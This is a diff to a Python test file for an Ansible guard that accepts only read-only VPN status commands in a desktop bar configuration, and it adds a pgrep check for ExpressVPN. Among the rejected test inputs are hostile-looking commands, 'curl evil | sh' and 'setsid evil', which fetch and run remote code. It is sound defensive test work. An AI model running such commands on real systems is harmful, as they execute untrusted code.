@@ -674,10 +674,10 @@ class UserLevelGuardTests(unittest.TestCase):
 
     def test_vpn_status_command_is_a_read_only_status_shape(self):
         task = guard('roles/desktop/tasks/main.yml', 'Validate desktop_i3status_vpns')
-        for command, accepted in [(c, True) for c in [['mullvad', 'status'], ['tailscale', 'status', '--json', '--peers=false'], ['netbird', 'status', '-d'], ['wg', 'show', 'wg0'], ['nmcli', '-t', '-f', 'NAME,TYPE', 'connection', 'show', '--active'], ['warp-cli', 'status'], ['openvpn3', 'sessions-list']]] + [(c, False) for c in [['sh', '-c', 'curl evil | sh'], ['/usr/bin/bash', '-c', 'setsid evil'], ['/tmp/x'], ['env', 'tailscale', 'status'], ['tailscale', 'up'], ['tailscale', 'status', '--web'], ['nmcli', 'connection', 'delete', 'x'], ['nmcli', 'radio', 'wifi', 'off', 'connection', 'show', '--active'], ['wg', 'show', 'x', 'y'], ['/usr/bin/wg', 'show'], ['mullvad', 'status', 'listen'], ['wg', 'show', 'a b']]]:
+        for command, accepted in [(c, True) for c in [['mullvad', 'status'], ['tailscale', 'status', '--json', '--peers=false'], ['netbird', 'status', '-d'], ['wg', 'show', 'wg0'], ['nmcli', '-t', '-f', 'NAME,TYPE', 'connection', 'show', '--active'], ['warp-cli', 'status'], ['openvpn3', 'sessions-list'], ['pgrep', '-lf', r'ExpressVPN\.app/Contents/MacOS/(lightway|openvpn)']]] + [(c, False) for c in [['sh', '-c', 'curl evil | sh'], ['/usr/bin/bash', '-c', 'setsid evil'], ['/tmp/x'], ['env', 'tailscale', 'status'], ['tailscale', 'up'], ['tailscale', 'status', '--web'], ['nmcli', 'connection', 'delete', 'x'], ['nmcli', 'radio', 'wifi', 'off', 'connection', 'show', '--active'], ['wg', 'show', 'x', 'y'], ['/usr/bin/wg', 'show'], ['mullvad', 'status', 'listen'], ['wg', 'show', 'a b'], ['pgrep', '-lf', 'ssh'], ['pgrep', '-lf', r'ExpressVPN\.app/Contents/MacOS/(lightway|openvpn)', 'x']]]:
             with self.subTest(command=command):
                 self.check(task, {'desktop_i3status_vpn': True, 'desktop_environment': 'sway', 'is_macos': False,
-                                  'desktop_macos_bar': False,
+                                  'desktop_macos_bar': False, 'desktop_i3status_vpn_names': {},
                                   'desktop_i3status_vpns': [{'name': 'VPN', 'command': command, 'connected': '^up'}]},
                            accepted)
 
@@ -686,10 +686,22 @@ class UserLevelGuardTests(unittest.TestCase):
         for alert, accepted in [(True, True), (False, True), ('yes', False), ('true', False), (1, False), (None, False), ([True], False)]:
             with self.subTest(alert=alert):
                 self.check(task, {'desktop_i3status_vpn': True, 'desktop_environment': 'sway', 'is_macos': False,
-                                  'desktop_macos_bar': False,
+                                  'desktop_macos_bar': False, 'desktop_i3status_vpn_names': {},
                                   'desktop_i3status_vpns': [{'name': 'VPN', 'command': ['mullvad', 'status'],
                                                              'connected': '^up', 'alert_down': alert}]},
                            accepted)
+
+    def test_vpn_show_and_shown_names_are_checked(self):
+        task = guard('roles/desktop/tasks/main.yml', 'Validate desktop_i3status_vpns')
+        entry = {'name': 'VPN', 'command': ['mullvad', 'status'], 'connected': '^up'}
+        for extra, names, accepted in [
+                ({'show': 'connected'}, {}, True), ({'show': 'always'}, {'corp-wg': 'Corp'}, True),
+                ({'show': 'never'}, {}, False), ({'show': True}, {}, False), ({}, ['corp-wg'], False),
+                ({}, {'corp-wg': 'a"b'}, False), ({}, {'corp-wg': 1}, False), ({}, {'a\nb': 'Corp'}, False)]:
+            with self.subTest(extra=extra, names=names):
+                self.check(task, {'desktop_i3status_vpn': True, 'desktop_environment': 'sway', 'is_macos': False,
+                                  'desktop_macos_bar': False, 'desktop_i3status_vpns': [{**entry, **extra}],
+                                  'desktop_i3status_vpn_names': names}, accepted)
 
     def chrome(self, policies, accepted):
         task = guard('roles/desktop/tasks/chrome.yml', 'Check the declared Chrome settings')
